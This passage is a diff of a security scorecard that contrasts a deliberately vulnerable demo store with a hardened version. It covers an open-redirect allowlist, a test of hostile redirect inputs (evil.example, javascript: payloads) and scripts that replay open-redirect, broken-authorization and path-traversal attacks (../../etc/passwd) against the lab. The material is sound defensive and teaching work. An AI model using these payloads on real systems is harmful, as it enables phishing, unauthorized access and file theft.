+        "code": "/**\n * The authorized post-login destinations: the in-app pages that send a\n * signed-out user to `/login?redirect=…`. Same-origin is necessary but not\n * sufficient: an unlisted same-origin path (an internal or callback page) is\n * just as unauthorized as an off-site URL. No external destination is\n * authorized; the only off-site hop is Google OAuth, which Clerk runs and\n * checks against its own allowed redirect origins.\n */\nexport const POST_LOGIN_DESTINATIONS: ReadonlySet<string> = new Set([\n  \"/profile\",\n  \"/profile/gift-cards\",\n  \"/gift-cards\",\n  \"/checkout/redeem\",\n  \"/admin\",\n  \"/admin/analytics\",\n  \"/admin/documents\",\n  \"/admin/live\",\n  \"/admin/products\",\n  \"/admin/reviews\",\n  \"/admin/suppliers\",\n]);\n\n/**\n * Open-redirect guard for `?redirect=`. The target must be a same-origin\n * relative path (a single leading \"/\", no \"//\" or \"/\\\" protocol-relative /\n * backslash tricks, no control characters) AND its path must be one of the\n * authorized POST_LOGIN_DESTINATIONS. Only that path is returned (attacker\n * query/fragment is dropped); anything else is ignored.\n */\nexport function safeRedirect(value: string | null | undefined): string | null {\n  if (!value || typeof value !== \"string\") return null;\n  if (value.length > 2048) return null;\n  if (!value.startsWith(\"/\")) return null;\n  if (value.startsWith(\"//\") || value.startsWith(\"/\\\\\")) return null;\n  if (/[\\u0000-\\u001f\\u007f\\\\]/.test(value)) return null;\n  try {\n    const url = new URL(value, \"https://realsec.invalid\");\n    if (url.origin !== \"https://realsec.invalid\") return null;\n    if (!POST_LOGIN_DESTINATIONS.has(url.pathname)) return null;\n    return url.pathname;\n  } catch {\n    return null;\n  }\n}",
         "file": "app/login/authShared.ts",
         "lineStart": 36,
-        "lineEnd": 55,
+        "lineEnd": 79,
         "lang": "ts",
         "note": null
       },
@@ -917,19 +943,19 @@
         {
           "kind": "test",
           "file": "scripts/attacks/07-open-redirect.test.mjs",
-          "code": "/**\n * Challenge 07: Open redirect to login bypass.\n * Writeup: https://koadt.github.io/oss-oopssec-store/posts/open-redirect-login-bypass\n *\n * OopsSec: /login?redirect=<anything> navigates there after sign-in,\n * including off-site (https://evil.example/login) and protocol-relative URLs.\n * RealSec control: app/login/authShared.ts `safeRedirect` keeps only\n * same-origin relative paths; everything else falls back to the default.\n */\nimport { test } from \"node:test\";\nimport assert from \"node:assert/strict\";\nimport { readRepoFile } from \"./lib.mjs\";\n\nconst { safeRedirect } = await import(\"../../app/login/authShared.ts\");\n\ntest(\"off-site and scheme-smuggling redirect targets are dropped\", () => {\n  for (const evil of [\n    \"https://evil.example/login\",\n    \"http://evil.example\",\n    \"//evil.example/login\",\n    \"/\\\\evil.example\",\n    \"\\\\\\\\evil.example\",\n    \"javascript:alert(document.cookie)\",\n    \"JaVaScRiPt:alert(1)\",\n    \"data:text/html,<script>alert(1)</script>\",\n    \"/%2F%2Fevil.example\",\n    \"/\\tevil\",\n    \"https:evil.example\",\n    \"\",\n    null,\n    undefined,\n  ]) {\n    const out = safeRedirect(evil);\n    if (out !== null) {\n      const url = new URL(out, \"https://realsec.invalid\");\n      assert.equal(url.origin, \"https://realsec.invalid\", `${JSON.stringify(evil)} escaped to ${out}`);\n      assert.ok(out.startsWith(\"/\") && !out.startsWith(\"//\"), `${JSON.stringify(evil)} became ${out}`);\n    }\n  }\n});\n\ntest(\"same-origin paths are kept\", () => {\n  assert.equal(safeRedirect(\"/profile\"), \"/profile\");\n  assert.equal(safeRedirect(\"/orders/search?status=PENDING#top\"), \"/orders/search?status=PENDING#top\");\n});\n\ntest(\"the login form only navigates to safeRedirect output\", () => {\n  const form = readRepoFile(\"app/login/LoginForm.tsx\");\n  assert.match(form, /const redirect = safeRedirect\\(searchParams\\.get\\(\"redirect\"\\)\\)/);\n  assert.doesNotMatch(form, /window\\.location(\\.href)?\\s*=/);\n});",
+          "code": "/**\n * Challenge 07: Open redirect to login bypass.\n * Writeup: https://koadt.github.io/oss-oopssec-store/posts/open-redirect-login-bypass\n *\n * OopsSec: /login?redirect=<anything> navigates there after sign-in,\n * including off-site (https://evil.example/login), protocol-relative URLs and\n * SAME-ORIGIN internal pages (/internal/oauth/callback, the writeup's exploit).\n * RealSec control: app/login/authShared.ts `safeRedirect` honours only an\n * allowlist of authorized post-login destinations; same-origin alone is not\n * enough. Everything else falls back to the default.\n */\nimport { test } from \"node:test\";\nimport assert from \"node:assert/strict\";\nimport { readRepoFile, walkRepo } from \"./lib.mjs\";\n\nconst { safeRedirect, POST_LOGIN_DESTINATIONS } = await import(\"../../app/login/authShared.ts\");\n\ntest(\"off-site and scheme-smuggling redirect targets are dropped\", () => {\n  for (const evil of [\n    \"https://evil.example/login\",\n    \"http://evil.example\",\n    \"//evil.example/login\",\n    \"/\\\\evil.example\",\n    \"\\\\\\\\evil.example\",\n    \"javascript:alert(document.cookie)\",\n    \"JaVaScRiPt:alert(1)\",\n    \"data:text/html,<script>alert(1)</script>\",\n    \"/%2F%2Fevil.example\",\n    \"/\\tevil\",\n    \"https:evil.example\",\n    \"\",\n    null,\n    undefined,\n  ]) {\n    assert.equal(safeRedirect(evil), null, `${JSON.stringify(evil)} was honoured`);\n  }\n});\n\ntest(\"same-origin but unauthorized targets are dropped (same-origin is not enough)\", () => {\n  for (const internal of [\n    \"/internal/oauth/callback\", // the OopsSec writeup's same-origin exploit target\n    \"/sso-callback\", // Clerk's OAuth return page, never a post-login destination\n    \"/monitoring/siem\",\n    \"/api/csrf\",\n    \"/login?redirect=https://evil.example\",\n    \"/profile/../internal/oauth/callback\",\n    \"/profile/\",\n    \"/PROFILE\",\n  ]) {\n    assert.equal(safeRedirect(internal), null, `${internal} was honoured`);\n  }\n});\n\ntest(\"authorized destinations are kept, without attacker query or fragment\", () => {\n  assert.equal(safeRedirect(\"/profile\"), \"/profile\");\n  assert.equal(safeRedirect(\"/admin/products\"), \"/admin/products\");\n  assert.equal(safeRedirect(\"/checkout/redeem?code=ATTACKER#x\"), \"/checkout/redeem\");\n});\n\ntest(\"every in-app login redirect the app emits is on the allowlist\", () => {\n  const emitted = new Set();\n  for (const file of walkRepo(\"app\")) {\n    if (!/\\.(ts|tsx)$/.test(file)) continue;\n    const src = readRepoFile(file);\n    for (const m of src.matchAll(/\\/login\\?redirect=(\\/[^\"'`$&#\\s]+)/g)) emitted.add(m[1]);\n    for (const m of src.matchAll(/useAdminGate\\(\"([^\"]+)\"\\)/g)) emitted.add(m[1]);\n  }\n  assert.ok(emitted.size >= 5, \"expected to find the app's login-redirect callers\");\n  for (const p of emitted) assert.ok(POST_LOGIN_DESTINATIONS.has(p), `${p} is sent to /login?redirect= but is not authorized`);\n});\n\ntest(\"the login form only navigates to safeRedirect output\", () => {\n  const form = readRepoFile(\"app/login/LoginForm.tsx\");\n  assert.match(form, /const redirect = safeRedirect\\(searchParams\\.get\\(\"redirect\"\\)\\)/);\n  assert.doesNotMatch(form, /window\\.location(\\.href)?\\s*=/);\n});",
           "lang": "js",
           "lineStart": 1,
-          "lineEnd": 51,
+          "lineEnd": 76,
           "redacted": false
         },
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[7] = async (H) => {\n  await H._ossUserId(\"owner\"); // ensure the parity owner exists so the password is on file\n  const pw = H._ossPassword(OSS_OWNER) ?? \"x\";\n  const doLogin = (redir) => async (page) => {\n    await inpageFetch(page, { url: `${OSS}/api/auth/login`, method: \"POST\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ email: OSS_OWNER, password: [redacted], redirect: redir }) });\n  };\n  await H.oss(\"oss-attack\", \"anon\", {\n    role: \"Open redirect → internal OAuth debug page\",\n    verdict: \"ALSO succeeds — off-site redirect + cookie-gated login bypass\",\n    note: \"The login flow honours an attacker-supplied redirect and, when one is present, sets an oauth_callback cookie scoped to /internal/oauth/callback — so a crafted login link both bounces the victim off-site AND unlocks the internal OAuth debug page (flag).\",\n    method: \"POST\",\n    path: \"/api/auth/login\",\n    contentType: JSON_CT,\n    body: { email: OSS_OWNER, password: [redacted], redirect: \"/internal/oauth/callback\" },\n    ui: {\n      steps: [\n        { goto: \"/profile\", wait: 1500, caption: \"1. Logged out, /profile bounces to /login?redirect=%2Fprofile — the app leaks a redirect parameter the attacker can control.\" },\n        { goto: \"/login?redirect=https://evil.example/phish\", wait: 1400, caption: \"2. A crafted login link, this time carrying an external redirect target.\" },\n        { act: async (page) => { await doLogin(\"https://evil.example/phish\")(page); await landOffsiteAct(\"https://evil.example/phish\")(page); }, wait: 500, caption: \"3. After signing in, the browser is forwarded off-site to evil.example — open redirect confirmed (banner stands in for the address bar Playwright can't shoot).\" },\n        { act: async (page) => { await page.context().clearCookies(); await page.goto(`${OSS}/internal/oauth/callback`, { waitUntil: \"domcontentloaded\" }).catch(() => {}); await page.waitForTimeout(600); await injectUrlBar(page); }, wait: 1000, caption: \"4. Typing /internal/oauth/callback directly does NOT work — with no cookie the internal page bounces you away.\" },\n        { act: async (page) => {\n            await doLogin(\"/internal/oauth/callback\")(page);\n            const c = (await page.context().cookies()).find((k) => k.name === \"oauth_callback\") || {};\n            await renderSectionsHere(page, \"DevTools — Application › Cookies\", \"POST /api/auth/login sets an oauth_callback cookie ONLY when a redirect is present\", [\n              { label: \"Set-Cookie (login response)\", text: `oauth_callback=${c.value || \"<token>\"}\\nPath=${c.path || \"/internal/oauth/callback\"}   HttpOnly   SameSite=${c.sameSite || \"Lax\"}`, color: \"#fca5a5\" },\n              { label: \"WHY IT MATTERS\", text: \"The cookie is scoped to Path=/internal/oauth/callback, so the browser sends it only to that internal route. Logging in through the crafted redirect link mints it — that is the login 'bypass' into the internal page.\", color: \"#94a3b8\" },\n            ]);\n          }, wait: 300, caption: \"5. DevTools → Application: logging in with redirect=/internal/oauth/callback sets an oauth_callback cookie scoped to that exact path (value masked).\" },\n        { act: async (page) => { await page.goto(`${OSS}/internal/oauth/callback`, { waitUntil: \"domcontentloaded\" }).catch(() => {}); await page.waitForTimeout(900); await injectUrlBar(page); }, after: async (page) => { await page.context().clearCookies(); }, wait: 1200, caption: \"6. With the cookie set, /internal/oauth/callback now renders the internal OAuth debug page — flag (masked).\" },\n      ],\n    },\n  });\n  await H.rsPage(\"rs-attack\", \"alice\", {\n    role: \"Signed-in user given ?redirect=//evil\",\n    verdict: \"refused — stays same-origin, no internal page\",\n    note: \"RealSec has no /internal/oauth/callback and sets no redirect-scoped cookie; safeRedirect (app/login/authShared.ts) drops any off-site or javascript: target to the default, so the browser stays on RealSec.\",\n    steps: [\n      { goto: \"/login?redirect=https://evil.example/phish\", wait: 1800, caption: \"1. The same crafted off-site redirect link on RealSec, opened by a signed-in user.\" },\n      { act: settleBarAct(1500), wait: 200, caption: \"2. safeRedirect drops the off-site target: the browser stays on RealSec (banner shows same-origin), never evil.example.\" },\n      { act: async (page) => { await page.goto(`${RS}/internal/oauth/callback`, { waitUntil: \"domcontentloaded\" }).catch(() => {}); await page.waitForTimeout(800); await injectUrlBar(page); }, wait: 1000, caption: \"3. There is no /internal/oauth/callback on RealSec — the route 404s; no cookie-gated internal page exists to reach.\" },\n    ],\n  });\n};",
+          "code": "ROWS[7] = async (H) => {\n  await H._ossUserId(\"owner\"); // ensure the parity owner exists so the password is on file\n  const pw = H._ossPassword(OSS_OWNER) ?? \"x\";\n  const doLogin = (redir) => async (page) => {\n    await inpageFetch(page, { url: `${OSS}/api/auth/login`, method: \"POST\", headers: { \"content-type\": \"application/json\" }, body: JSON.stringify({ email: OSS_OWNER, password: [redacted], redirect: redir }) });\n  };\n  await H.oss(\"oss-attack\", \"anon\", {\n    role: \"Open redirect → internal OAuth debug page\",\n    verdict: \"ALSO succeeds — off-site redirect + cookie-gated login bypass\",\n    note: \"The login flow honours an attacker-supplied redirect and, when one is present, sets an oauth_callback cookie scoped to /internal/oauth/callback — so a crafted login link both bounces the victim off-site AND unlocks the internal OAuth debug page (flag).\",\n    method: \"POST\",\n    path: \"/api/auth/login\",\n    contentType: JSON_CT,\n    body: { email: OSS_OWNER, password: [redacted], redirect: \"/internal/oauth/callback\" },\n    ui: {\n      steps: [\n        { goto: \"/profile\", wait: 1500, caption: \"1. Logged out, /profile bounces to /login?redirect=%2Fprofile — the app leaks a redirect parameter the attacker can control.\" },\n        { goto: \"/login?redirect=https://evil.example/phish\", wait: 1400, caption: \"2. A crafted login link, this time carrying an external redirect target.\" },\n        { act: async (page) => { await doLogin(\"https://evil.example/phish\")(page); await landOffsiteAct(\"https://evil.example/phish\")(page); }, wait: 500, caption: \"3. After signing in, the browser is forwarded off-site to evil.example — open redirect confirmed (banner stands in for the address bar Playwright can't shoot).\" },\n        { act: async (page) => { await page.context().clearCookies(); await page.goto(`${OSS}/internal/oauth/callback`, { waitUntil: \"domcontentloaded\" }).catch(() => {}); await page.waitForTimeout(600); await injectUrlBar(page); }, wait: 1000, caption: \"4. Typing /internal/oauth/callback directly does NOT work — with no cookie the internal page bounces you away.\" },\n        { act: async (page) => {\n            await doLogin(\"/internal/oauth/callback\")(page);\n            const c = (await page.context().cookies()).find((k) => k.name === \"oauth_callback\") || {};\n            await renderSectionsHere(page, \"DevTools — Application › Cookies\", \"POST /api/auth/login sets an oauth_callback cookie ONLY when a redirect is present\", [\n              { label: \"Set-Cookie (login response)\", text: `oauth_callback=${c.value || \"<token>\"}\\nPath=${c.path || \"/internal/oauth/callback\"}   HttpOnly   SameSite=${c.sameSite || \"Lax\"}`, color: \"#fca5a5\" },\n              { label: \"WHY IT MATTERS\", text: \"The cookie is scoped to Path=/internal/oauth/callback, so the browser sends it only to that internal route. Logging in through the crafted redirect link mints it — that is the login 'bypass' into the internal page.\", color: \"#94a3b8\" },\n            ]);\n          }, wait: 300, caption: \"5. DevTools → Application: logging in with redirect=/internal/oauth/callback sets an oauth_callback cookie scoped to that exact path (value masked).\" },\n        { act: async (page) => { await page.goto(`${OSS}/internal/oauth/callback`, { waitUntil: \"domcontentloaded\" }).catch(() => {}); await page.waitForTimeout(900); await injectUrlBar(page); }, after: async (page) => { await page.context().clearCookies(); }, wait: 1200, caption: \"6. With the cookie set, /internal/oauth/callback now renders the internal OAuth debug page — flag (masked).\" },\n      ],\n    },\n  });\n  await H.rsPage(\"rs-attack\", \"alice\", {\n    role: \"Signed-in user given ?redirect=https://evil.example\",\n    verdict: \"refused — not an authorized destination, no internal page\",\n    note: \"safeRedirect (app/login/authShared.ts) honours only an allowlist of authorized post-login pages (POST_LOGIN_DESTINATIONS). Same-origin is required but not enough: off-site, protocol-relative, backslash and javascript: targets are refused, and so are unlisted same-origin paths such as /internal/oauth/callback. RealSec has no such page and needs none, because Clerk runs the Google OAuth round-trip and its callback. No redirect ever mints a cookie.\",\n    steps: [\n      { goto: \"/login?redirect=https://evil.example/phish\", wait: 1800, caption: \"1. The same crafted off-site link (/login?redirect=https://evil.example/phish), opened on RealSec by a signed-in user.\" },\n      { act: settleBarAct(1500), wait: 200, caption: \"2. RealSec does not follow the parameter: the browser stays on RealSec (banner shows the same origin), never evil.example. After a sign-in, safeRedirect refuses it too, because only allowlisted post-login pages are honoured (see the attack test).\" },\n      { act: async (page) => { await page.goto(`${RS}/internal/oauth/callback`, { waitUntil: \"domcontentloaded\" }).catch(() => {}); await page.waitForTimeout(800); await injectUrlBar(page); }, wait: 1000, caption: \"3. There is no /internal/oauth/callback on RealSec. The route 404s, and safeRedirect would refuse it anyway, because a same-origin path that is not on the allowlist is not an authorized destination.\" },\n    ],\n  });\n};",
           "lang": "js",
-          "lineStart": 1017,
-          "lineEnd": 1059,
+          "lineStart": 1054,
+          "lineEnd": 1096,
           "redacted": true
         }
       ],
@@ -939,9 +965,9 @@
         "events": [],
         "shot": null,
         "oss": "OopsSec records no security event for this — it ships no security-event store.",
-        "note": "The control acts in-flow without rejecting a request (the redirect target is sanitised to same-origin, or the input is rendered as inert text), so there is no server-side security event.",
+        "note": "The control acts in-flow without rejecting a request (an unauthorized redirect target falls back to the default page, or the input is rendered as inert text), so there is no server-side security event.",
         "gap": {
-          "reason": "The control acts in-flow without rejecting a request (the redirect target is sanitised to same-origin, or the input is rendered as inert text), so there is no server-side security event.",
+          "reason": "The control acts in-flow without rejecting a request (an unauthorized redirect target falls back to the default page, or the input is rendered as inert text), so there is no server-side security event.",
           "recommendation": "Low value — nothing is blocked server-side; the attack simply has no effect.",
           "worth": false
         }
@@ -1072,8 +1098,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[8] = async (H) => {\n  const ossWid = await ossCreateWishlist(H, \"owner\", \"Owner list\");\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Owner reads their own wishlist\", verdict: \"succeeds\", note: `The owner reads their own wishlist; the Wishlists page renders the lists they own.`, method: \"GET\", path: `/api/wishlists/${ossWid ?? \"wl-bob-001\"}`, ui: { steps: [\n    { goto: \"/wishlists\", wait: 1800, caption: \"1. The owner's Wishlists page shows only their own lists.\" },\n    { request: true, caption: \"2. Opening a list fires GET /api/wishlists/{own-id} and returns the owner's own items.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"attacker\", { role: \"A different logged-in user reads it\", verdict: \"ALSO succeeds — BOLA\", note: \"Any logged-in user reads any wishlist by id — no ownership check. The attacker copies the Network request and swaps the id to another user's list; the note field carries the flag.\", method: \"GET\", path: `/api/wishlists/${ossWid ?? \"wl-bob-001\"}`, ui: { steps: [\n    { goto: \"/wishlists\", wait: 1800, caption: \"1. The attacker logs in and opens their own Wishlists page — it offers no field to view anyone else's list.\" },\n    { act: panelAct(\"DevTools — Network\", \"The app fetches a wishlist by id with the attacker's own cookie — the id is the only thing identifying whose list it is\", [\n      { label: \"Request\", text: \"GET /api/wishlists/wl-alice-001\\nCookie: authToken=[redacted] redacted]\", color: \"#67e8f9\" },\n      { label: \"ATTACK\", text: \"There is no ownership check — swap the id in the path to another user's list (e.g. wl-internal-001) and the server returns it.\", color: \"#fca5a5\" },\n    ]), wait: 300, caption: \"2. DevTools → Network: the list fetch is just GET /api/wishlists/{id} with the caller's cookie; only the id identifies the owner.\" },\n    { request: true, caption: \"3. Swapping the id to another user's wishlist returns that victim's items and note — the flag is in the note (masked).\" },\n  ] } });\n  const wid = await rsCreateWishlist(H, \"alice\", \"Alice holiday list\");\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: `wishlists.get (convex/wishlists.ts:56) returns the list to its owner. alice reads her own list; her Wishlists page shows it.`, kind: \"query\", path: \"wishlists:get\", args: { id: wid ?? \"x\" }, ui: { url: \"/wishlists\", wait: 1800 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: \"refused — null (404-by-design)\", note: `mallory reads alice's private list: null (convex/wishlists.ts:62/65); a write would get \"Wishlist not found\". Her own Wishlists page shows only her lists, never alice's.`, kind: \"query\", path: \"wishlists:get\", args: { id: wid ?? \"x\" }, ui: { url: \"/wishlists\", wait: 1800 } });\n};",
           "lang": "js",
-          "lineStart": 793,
-          "lineEnd": 810,
+          "lineStart": 805,
+          "lineEnd": 822,
           "redacted": true
         }
       ],
@@ -1212,8 +1238,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[9] = async (H) => {\n  await H.oss(\"oss-legit\", \"admin\", { role: \"Admin\", verdict: \"succeeds\", note: \"Admin sets the broadcast.\", method: \"POST\", path: \"/api/live/stream\", contentType: JSON_CT, body: { liveVideoId: \"dQw4w9WgXcQ\" }, ui: { url: \"/admin/live\", wait: 1500 } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"Non-privileged customer\", verdict: \"ALSO succeeds — BFLA\", note: \"A customer hijacks the broadcast; no function-level authz.\", method: \"POST\", path: \"/api/live/stream\", contentType: JSON_CT, body: { liveVideoId: \"dQw4w9WgXcQ\" }, ui: { url: \"/admin/live\", wait: 1500 } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"stream.update (convex/stream.ts:45) runs requireAdmin; the verified ADMIN_EMAIL admin may set the broadcast.\", kind: \"mutation\", path: \"stream:update\", args: { liveVideoId: \"dQw4w9WgXcQ\" }, ui: { url: \"/admin/live\", wait: 1500 } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: 'refused — \"Forbidden\"', note: \"A non-admin calling stream.update is refused server-side (requireAdmin).\", kind: \"mutation\", path: \"stream:update\", args: { liveVideoId: \"dQw4w9WgXcQ\" }, ui: { url: \"/admin/live\", wait: 1500 } });\n};",
           "lang": "js",
-          "lineStart": 813,
-          "lineEnd": 818,
+          "lineStart": 825,
+          "lineEnd": 830,
           "redacted": false
         }
       ],
@@ -1236,14 +1262,14 @@
       "name": "Path traversal (documents / files API)",
       "category": "Path traversal",
       "accessControl": false,
-      "context": "OopsSec's files API takes a filename and reads it off disk, so '../flag.txt' walks out of the intended folder and returns arbitrary files. An attacker reads server files outside the document area. RealSec never reads files by user-supplied path: invoices are looked up by a strict ORD-<digits> id and rendered from data in memory.",
+      "context": "OopsSec's files API takes a filename and reads it off disk, so '../flag.txt' walks out of the intended folder and returns arbitrary files. An attacker reads server files outside the document area. RealSec provides the same document feature but serves files from memory by id: the admin document repository is a fixed virtual tree, and an invoice is looked up by a strict ORD-<digits> order id in Convex and rendered as a PDF in memory. No request value is ever joined onto a filesystem path, so ../ payloads just get 404 File not found.",
       "owasp": "A01:2021 Broken Access Control",
       "cwe": "CWE-22",
       "rsClass": "architectural",
       "rsResult": "Not present — no equivalent surface",
       "ossSummary": "ALSO succeeds — arbitrary file read",
-      "rsSummary": "refused — 404 (no file route)",
-      "control": "No filesystem reads; ORD-<digits> allow-list, PDF in memory.",
+      "rsSummary": "refused — 404 File not found (id allow-list)",
+      "control": "Files served from memory by id: invoices looked up by an ^ORD-\\d{1,9}$ order id in Convex and rendered as a PDF in memory; no route reads the filesystem (app/api/admin/documents/invoice/route.ts).",
       "test": "scripts/attacks/10-path-traversal.test.mjs",
       "writeup": "https://koadt.github.io/oss-oopssec-store/posts/path-traversal-documents-api",
       "cells": [
@@ -1288,17 +1314,57 @@
           "uiView": true
         },
         {
+          "slot": "rs-legit",
+          "site": "RealSec",
+          "role": "Admin (admin@example.com) opens an invoice by id",
+          "verdict": "allowed — positive control",
+          "note": "The admin document repository is a fixed virtual tree (readme.txt + one invoice per order). An invoice is fetched by order id from /api/admin/documents/invoice (admin-only), looked up in Convex by orders.invoiceData and rendered as a PDF in memory.",
+          "curl": "curl -i -X GET \"$REALSEC/api/admin/documents/invoice?order=ORD-071\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "HTTP 200 OK\ncontent-type: application/pdf\n\n[PDF document (valid %PDF header) — binary body not shown]",
+          "shots": [
+            {
+              "src": "/security/scorecard/10-rs-legit-1.jpg",
+              "caption": "1. RealSec's document repository (/admin/documents, admin-only) is a fixed virtual tree, readme.txt plus an invoices folder, not a directory on disk."
+            },
+            {
+              "src": "/security/scorecard/10-rs-legit-2.jpg",
+              "caption": "2. invoices/ lists one invoice-ORD-….pdf per order, built from the admin-only orders.adminList query."
+            },
+            {
+              "src": "/security/scorecard/10-rs-legit-3.jpg",
+              "caption": "3. An invoice is looked up by its order id in Convex (orders.invoiceData). This is the in-memory data the PDF is drawn from; no file path is involved."
+            },
+            {
+              "src": "/security/scorecard/10-rs-legit-4.jpg",
+              "caption": "4. The legitimate request: GET /api/admin/documents/invoice?order=ORD-… returns the invoice as application/pdf, rendered in memory."
+            }
+          ],
+          "uiView": true
+        },
+        {
           "slot": "rs-attack",
           "site": "RealSec",
-          "role": "Anyone",
-          "verdict": "refused — 404 (no file route)",
-          "note": "RealSec has no route that maps a client path onto the filesystem; there is nothing to traverse. (Artifact row.)",
-          "curl": "curl -i -X GET \"$REALSEC/api/files?file=..%2Fflag.txt\"",
-          "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
+          "role": "Admin sends a traversal path to the real document API",
+          "verdict": "refused — 404 File not found (id allow-list)",
+          "note": "Even the authorised admin cannot traverse: the order value must match ^ORD-\\d{1,9}$ before anything is looked up, so ../ payloads get 404 File not found. The OopsSec /api/files reader does not exist (404).",
+          "curl": "curl -i -X GET \"$REALSEC/api/admin/documents/invoice?order=..%2F..%2F..%2F..%2Fetc%2Fpasswd\" \\\n  -H 'cookie: $SESSION_COOKIE'",
+          "output": "HTTP 404 Not Found\ncontent-type: application/json\n\n{\"error\":\"File not found\"}",
           "shots": [
             {
               "src": "/security/scorecard/10-rs-attack-1.jpg",
-              "caption": "RealSec serves only defined routes and public/ — GET /api/files 404s; no client path ever reaches the filesystem, so there is nothing to traverse."
+              "caption": "1. RealSec serves only defined routes and public/ — GET /api/files 404s; no client path ever reaches the filesystem, so there is nothing to traverse."
+            },
+            {
+              "src": "/security/scorecard/10-rs-attack-2.jpg",
+              "caption": "2. In the document repository, a typed traversal name (../../.env) is only looked up in the virtual tree. The result is Error: File not found, and no file request is sent."
+            },
+            {
+              "src": "/security/scorecard/10-rs-attack-3.jpg",
+              "caption": "3. Sent straight to the real document API as the admin, ?order=../../../../etc/passwd fails the ^ORD-\\d{1,9}$ allow-list: 404 File not found, before any lookup."
+            },
+            {
+              "src": "/security/scorecard/10-rs-attack-4.jpg",
+              "caption": "4. A path smuggled after a valid id (ORD-…/../../.env) fails the same anchored allow-list: 404 File not found."
             }
           ],
           "uiView": true
@@ -1326,27 +1392,27 @@
         {
           "kind": "evidence",
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
-          "code": "ROWS[10] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Reader opens a document by name\", verdict: \"succeeds\", note: \"The documents API reads a file named in ?file= from the intended directory; a normal name returns that file.\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"readme.txt\")}`, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"The documents API reads a file by the name in ?file= — the name is joined straight onto a server directory path\", [ { label: \"Request\", text: \"GET /api/files?file=readme.txt\", color: \"#67e8f9\" }, { label: \"Note\", text: \"The ?file= value is taken from the query string and joined onto the documents directory with no normalisation.\" } ]), caption: \"1. The documents API takes a filename in ?file= and reads it from a server directory.\" },\n    { request: true, caption: \"2. A normal name (readme.txt) returns the intended file — the feature works as designed.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Reader sends ?file=../flag.txt\", verdict: \"ALSO succeeds — arbitrary file read\", note: \"A traversal path escapes the intended directory and reads a server file.\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"../flag.txt\")}`, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"Swap the filename for a traversal path — ../ climbs out of the intended directory\", [ { label: \"Edited request\", text: \"GET /api/files?file=../flag.txt\", color: \"#fca5a5\" }, { label: \"Note\", text: \"No path normalisation or allow-list, so ../ is honoured and the join escapes the documents directory.\" } ]), caption: \"1. Replace the name with a traversal path (../flag.txt) — nothing normalises or allow-lists it.\" },\n    { request: true, caption: \"2. The same endpoint returns a file outside the intended directory: the flag (masked).\" },\n  ] } });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anyone\", verdict: \"refused — 404 (no file route)\", note: \"RealSec has no route that maps a client path onto the filesystem; there is nothing to traverse. (Artifact row.)\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"../flag.txt\")}`, ui: { steps: [\n    { request: true, caption: \"RealSec serves only defined routes and public/ — GET /api/files 404s; no client path ever reaches the filesystem, so there is nothing to traverse.\" },\n  ] } });\n};",
+          "code": "ROWS[10] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"Reader opens a document by name\", verdict: \"succeeds\", note: \"The documents API reads a file named in ?file= from the intended directory; a normal name returns that file.\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"readme.txt\")}`, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"The documents API reads a file by the name in ?file= — the name is joined straight onto a server directory path\", [ { label: \"Request\", text: \"GET /api/files?file=readme.txt\", color: \"#67e8f9\" }, { label: \"Note\", text: \"The ?file= value is taken from the query string and joined onto the documents directory with no normalisation.\" } ]), caption: \"1. The documents API takes a filename in ?file= and reads it from a server directory.\" },\n    { request: true, caption: \"2. A normal name (readme.txt) returns the intended file — the feature works as designed.\" },\n  ] } });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Reader sends ?file=../flag.txt\", verdict: \"ALSO succeeds — arbitrary file read\", note: \"A traversal path escapes the intended directory and reads a server file.\", method: \"GET\", path: `/api/files?file=${encodeURIComponent(\"../flag.txt\")}`, ui: { steps: [\n    { act: panelAct(\"DevTools — Network\", \"Swap the filename for a traversal path — ../ climbs out of the intended directory\", [ { label: \"Edited request\", text: \"GET /api/files?file=../flag.txt\", color: \"#fca5a5\" }, { label: \"Note\", text: \"No path normalisation or allow-list, so ../ is honoured and the join escapes the documents directory.\" } ]), caption: \"1. Replace the name with a traversal path (../flag.txt) — nothing normalises or allow-lists it.\" },\n    { request: true, caption: \"2. The same endpoint returns a file outside the intended directory: the flag (masked).\" },\n  ] } });\n  // RealSec's document API serves files from memory, keyed by id: an invoice is\n  // looked up by order number in Convex and drawn as a PDF in memory. No request\n  // value is ever joined onto a filesystem path. Use an order of a demo account.\n  const order = await rsDemoOrderId(H, \"alice@example.com\");\n  const docs = \"/admin/documents\";\n  await H.rsRoute(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com) opens an invoice by id\", verdict: \"allowed — positive control\", note: \"The admin document repository is a fixed virtual tree (readme.txt + one invoice per order). An invoice is fetched by order id from /api/admin/documents/invoice (admin-only), looked up in Convex by orders.invoiceData and rendered as a PDF in memory.\", method: \"GET\", path: `/api/admin/documents/invoice?order=${order}`, ui: { steps: [\n    { 